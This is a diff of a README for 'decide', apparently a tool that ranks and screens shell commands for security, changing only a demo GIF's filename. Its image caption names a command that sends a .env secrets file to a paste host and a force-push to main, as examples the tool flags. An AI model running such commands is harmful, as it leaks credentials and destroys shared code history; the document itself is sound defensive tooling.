@@ -17,7 +17,7 @@ decide run security src                                  # rank a codebase
 Run it from your shell, in CI, or from
 [Claude Code](#audit-a-whole-codebase-from-claude-code).
 
-[![decide passes ls -la src, flags git push --force origin main as destructive, and flags curl -d @.env paste.example.com as a leak](https://files.deepnoodle.ai/decide/site/landing-8048b29e5adf.gif)](https://decide.deepnoodle.ai)
+[![decide passes ls -la src, flags git push --force origin main as destructive, and flags curl -d @.env paste.example.com as a leak](https://files.deepnoodle.ai/decide/site/landing-8601c71a0ea1.gif)](https://decide.deepnoodle.ai)
 
 ## Why not just call an LLM?
 
